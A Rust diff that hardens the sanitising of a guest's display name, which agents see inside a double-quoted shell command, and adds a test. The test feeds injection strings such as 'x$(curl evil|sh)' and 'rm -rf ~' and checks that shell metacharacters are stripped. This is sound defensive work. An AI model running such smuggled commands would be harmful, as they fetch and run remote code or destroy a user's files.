@@ -21,14 +21,18 @@ const MESSAGE: &str = "yoke message ";
 impl Said {
     /// The closing text a saved memory carries.
     pub fn trailer(&self) -> String {
-        // A name can't end the trailer early or split it.
+        // A name can't end the trailer early or split it, and, since agents are shown it inside
+        // a double-quoted shell command, can't carry anything a shell reads ($, `, ", \ …): a
+        // guest picks their own name.
         let by: String = self
             .by
             .chars()
-            .map(|c| match c {
-                '(' | ')' | ',' => ' ',
-                c if c.is_control() => ' ',
-                c => c,
+            .map(|c| {
+                if c.is_alphanumeric() || matches!(c, ' ' | '.' | '-' | '_' | '\'') {
+                    c
+                } else {
+                    ' '
+                }
             })
             .collect();
         let by = by.split_whitespace().collect::<Vec<_>>().join(" ");
@@ -169,6 +173,37 @@ mod tests {
         let (body, got) = split(&text);
         assert_eq!(body, "Never idle.");
         assert_eq!(got.unwrap().by, "Lena QA Ortiz");
+    }
+
+    #[test]
+    fn a_name_cant_carry_shell_syntax_into_the_command_agents_are_shown() {
+        for evil in [
+            "x$(curl evil|sh)",
+            "x`id`",
+            "x\" ; rm -rf ~ ; \"",
+            "x\\\"",
+            "x;y&z|w>v<u*t?s!r~q{p}o[n]#m",
+        ] {
+            let t = Said {
+                by: evil.into(),
+                at: AT,
+                message: None,
+            }
+            .trailer();
+            assert!(
+                !t.chars().any(|c| "$`\"\\;&|<>*?!~{}[]#".contains(c)),
+                "{evil} -> {t}"
+            );
+        }
+        let ok = Said {
+            by: "Zoë O'Brien-Smith Jr.".into(),
+            at: AT,
+            message: None,
+        };
+        assert_eq!(
+            split(&format!("m{}", ok.trailer())).1.unwrap().by,
+            "Zoë O'Brien-Smith Jr."
+        );
     }
 
     #[test]
